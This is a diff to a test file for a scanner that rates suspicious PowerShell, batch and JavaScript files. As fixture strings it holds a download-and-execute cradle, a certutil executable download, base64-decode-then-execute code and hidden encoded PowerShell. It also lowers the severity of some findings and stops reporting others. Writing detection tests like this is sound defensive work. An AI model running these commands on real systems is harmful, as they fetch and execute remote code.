@@ -54,7 +54,7 @@ def test_suspicious_script_severity_scales(tmp_path):
     for f in (bad, mild, benign):
         scanner.scan_path(f, res)
     sev = {x.path.split("/")[-1].split("\\")[-1]: x.severity.value for x in res.findings}
-    assert sev == {"x.ps1": "high", "y.ps1": "low"}
+    assert sev == {"x.ps1": "high"}  # a lone download is normal and is no longer reported
 
 
 def test_user_threat_list_is_loaded(tmp_path, monkeypatch):
@@ -71,3 +71,26 @@ def test_merge_dedupes_same_issue_from_two_modules():
     a.add(Finding("firewall", "Public firewall profile is OFF", Severity.HIGH, "State: OFF"))
     b.add(Finding("fixer", "Public firewall profile is OFF", Severity.HIGH, "State: OFF"))
     assert len(reports.merge([a, b]).findings) == 1
+
+
+def test_script_noise_is_filtered(tmp_path):
+    cases = {
+        "installer.ps1": ("iex ((New-Object Net.WebClient).DownloadString('https://x/install.ps1'))", "low"),
+        "obf.ps1": ("[Convert]::FromBase64String($a); iex $b", "medium"),
+        "lolbin.bat": ("certutil -urlcache -f http://e/a.exe a.exe", "low"),
+        "plain.ps1": ("Invoke-WebRequest https://x -OutFile y", None),
+        "node.js": ("const x = require('child_process'); // iex DownloadString", None),
+        "wsh.js": ("var s = new ActiveXObject('WScript.Shell'); var c='-w hidden -enc " + "A" * 30 + "'", "medium"),
+    }
+    res = ScanResult()
+    for name, (text, _) in cases.items():
+        (tmp_path / name).write_text(text)
+        scanner.scan_path(tmp_path / name, res)
+    got = {x.path.split("/")[-1]: x.severity.value for x in res.findings}
+    assert got == {k: v for k, (_, v) in cases.items() if v}
+    nm = tmp_path / "node_modules"
+    nm.mkdir()
+    (nm / "a.ps1").write_text("-w hidden -enc " + "A" * 30)
+    res2 = ScanResult()
+    scanner.scan_path(nm / "a.ps1", res2)
+    assert not res2.findings
